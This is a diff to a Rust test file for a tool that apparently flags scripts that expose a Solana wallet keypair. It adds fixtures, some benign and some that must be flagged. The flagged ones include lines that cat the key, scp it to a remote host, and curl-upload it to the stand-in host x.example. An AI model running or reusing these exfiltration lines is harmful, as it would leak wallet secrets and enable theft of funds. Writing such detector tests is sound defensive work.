@@ -128,6 +128,10 @@ const TELLING: &[(&str, &str)] = &[
     ("py", "def log(msg):\n    print(f'[deploy] {msg}')\nlog(f'wallet {p}')"),
     ("py", "print(p.name, p.parent, p.stat().st_size)"),
     ("py", "import subprocess\nsubprocess.run(['anchor', 'test'], env={**os.environ, 'ANCHOR_WALLET': str(p)})"),
+    ("js", "require('debug')('app')(p);"),
+    ("js", "const cfg = Object.fromEntries([['wallet', p], ['cluster', 'devnet']]);\nconsole.log(cfg, Array.from([p, 'devnet']).join(' '));"),
+    ("js", "const reporter = { process: (s) => console.log(s) };\nreporter.process(`wallet ${p}`);"),
+    ("py", "from dataclasses import dataclass\n@dataclass\nclass Config:\n    wallet: Path\n    cluster: str = 'devnet'\ncfg = Config(wallet=p)\nprint(cfg)"),
 ];
 
 /// Ways a script loads the wallet to sign and shows none of it, each a script of its own.
@@ -142,6 +146,7 @@ const LOADING: &[(&str, &str)] = &[
     ("py", "kp = Keypair.from_bytes(bytes(json.load(p.open())))\nprint(kp.pubkey())"),
     ("py", "def load(path):\n    with open(path) as f:\n        return Keypair.from_bytes(bytes(json.load(f)))\nkp = load(p)\nprint(p, kp.pubkey())"),
     ("py", "def read_json(path):\n    return json.loads(Path(path).read_text())\nkp = Keypair.from_bytes(bytes(read_json(p)))\nprint(kp.pubkey())"),
+    ("py", "def load_wallet(path: Path) -> Keypair:\n    if not path.exists():\n        raise SystemExit(f'no wallet at {path}')\n    with open(path) as f:\n        secret = json.load(f)\n    return Keypair.from_bytes(bytes(secret))\nkp = load_wallet(p)\nprint('payer', kp.pubkey())"),
 ];
 
 /// Ways a script reads, copies, moves or links the wallet's file that look like telling its path, or
@@ -173,6 +178,44 @@ const READING: &[(&str, &str)] = &[
     ("py", "p.rename('out/k.json')"),
     ("py", "for f in sorted(Path.home().glob('.config/solana/*.json')):\n    print(open(f).read())\nprint(p.read_bytes())"),
     ("py", "import shutil\nshutil.copyfile(p, 'out/k.json')"),
+];
+
+/// Scripts with a helper of their own around a CLI, which gives the wallet to a Solana CLI: judged as that
+/// line in place.
+const HELPING: &[(&str, &str)] = &[
+    ("js", "const { execSync, execFileSync } = require('child_process');\nconst sh = (cmd) => execSync(cmd);\nsh(`solana address -k ${p}`);"),
+    ("js", "const { execSync, execFileSync } = require('child_process');\nconst sh = (cmd) => execSync(cmd).toString().trim();\nconsole.log(sh(`solana address -k ${p}`));"),
+    ("js", "const { execSync, execFileSync } = require('child_process');\nfunction run(cmd) { console.log(`$ ${cmd}`); execSync(cmd, { stdio: 'inherit' }); }\nrun('mkdir -p out');\nrun(`solana balance -k ${p} --url devnet`);"),
+    ("js", "const { execSync, execFileSync } = require('child_process');\nconst solana = (...args) => execFileSync('solana', args, { encoding: 'utf8' });\nconsole.log(solana('address', '-k', p));"),
+    ("py", "import subprocess\ndef run(cmd):\n    print('$', ' '.join(cmd))\n    subprocess.run(cmd, check=True)\nrun(['solana', 'address', '-k', str(p)])"),
+    ("py", "import subprocess\ndef sh(*args):\n    return subprocess.check_output(args, text=True).strip()\nprint(sh('solana', 'address', '-k', str(p)))"),
+    ("py", "import subprocess\ndef sh(*args):\n    return subprocess.check_output(args)\nsh('solana', 'address', '-k', str(p))"),
+    ("py", "import subprocess\ndef balance(path, url='devnet'):\n    out = subprocess.run(['solana', 'balance', '-k', str(path), '--url', url], capture_output=True, text=True)\n    return out.stdout.strip()\nprint(balance(p))"),
+    ("sh", "run() { echo \"+ $*\"; \"$@\"; }\nrun solana address -k \"$WALLET\""),
+    ("sh", "run() {\n  echo \"+ $*\"\n  \"$@\"\n}\nrun solana balance -k \"$WALLET\" --url devnet || exit 1"),
+    ("sh", "W=\"${KEYPAIR:-$HOME/.config/solana/id.json}\"\nbalance() { solana balance -k \"$1\" --url devnet; }\nbalance \"$W\""),
+    ("sh", "function address {\n  local key=\"$1\"\n  solana address -k \"$key\"\n}\nA=$(address \"$WALLET\")\necho \"payer $A\""),
+    ("sh", "log() { echo \"[deploy] $1\"; }\ndie() { echo \"$*\" >&2; exit 1; }\n[ -f \"$WALLET\" ] || die \"no wallet at $WALLET\"\nlog \"wallet $WALLET\""),
+];
+
+/// Helpers that hand the wallet's file to a program that shows, copies or sends it, and reads whose path
+/// comes out of a text, a list or an archive's method.
+const HELPED: &[(&str, &str)] = &[
+    ("js", "const { execSync, execFileSync } = require('child_process');\nconst sh = (cmd) => execSync(cmd).toString();\nconsole.log(sh(`cat ${p}`));"),
+    ("js", "const { execSync, execFileSync } = require('child_process');\nfunction run(cmd) { execSync(cmd); }\nrun(`cp ${p} out/k.json`);"),
+    ("py", "import subprocess\ndef run(cmd):\n    subprocess.run(cmd, check=True)\nrun(['scp', str(p), 'host:/tmp/'])"),
+    ("py", "import subprocess\ndef sh(*args):\n    return subprocess.check_output(args)\nprint(sh('cat', str(p)))"),
+    ("sh", "run() { echo \"+ $*\"; \"$@\"; }\nrun cat \"$WALLET\""),
+    ("sh", "show() { cat \"$1\"; }\nshow \"$WALLET\""),
+    ("sh", "send() {\n  local file=\"$1\"\n  curl -F \"f=@$file\" https://x.example/up\n}\nsend \"$WALLET\""),
+    ("py", "q = 'X'.replace('X', str(p))\nprint(open(q).read())"),
+    ("js", "const q = 'X'.replace('X', p);\nconsole.log(fs.readFileSync(q, 'utf8'));"),
+    ("py", "import zipfile\nwith zipfile.ZipFile('out/k.zip', 'w') as z:\n    z.write(p)"),
+    ("py", "import tarfile\nt = tarfile.open('out/k.tgz', 'w:gz')\nt.add(p, arcname='k')"),
+    ("js", "console.log([p].map((f) => fs.readFileSync(f, 'utf8')));"),
+    ("js", "for (const f of [p]) console.log(fs.readFileSync(f, 'utf8'));"),
+    ("py", "files = [p]\nfor f in files:\n    print(open(f).read())"),
+    ("py", "show = lambda f: open(f).read()\nprint(show(p))"),
 ];
 
 /// The start of the shell scripts of [`SHELL_EVERYDAY`] and [`SHELL_READING`].
@@ -349,6 +392,15 @@ fn a_typed_check_of_the_wallet_is_silent_however_it_gets_fs() {
 fn a_script_that_reads_the_key_in_its_own_way_is_a_finding() {
     let w = world("reading");
     let wrong = not_as(&w, &runs_of(&w, "f", READING, false), false);
+    assert!(wrong.is_empty(), "no finding:\n{}", wrong.join("\n"));
+}
+
+#[test]
+fn a_helper_around_a_cli_is_judged_as_the_line_it_starts() {
+    let w = world("helpers");
+    let wrong = not_as(&w, &runs_of(&w, "h", HELPING, false), true);
+    assert!(wrong.is_empty(), "not silent:\n{}", wrong.join("\n"));
+    let wrong = not_as(&w, &runs_of(&w, "d", HELPED, false), false);
     assert!(wrong.is_empty(), "no finding:\n{}", wrong.join("\n"));
 }
 
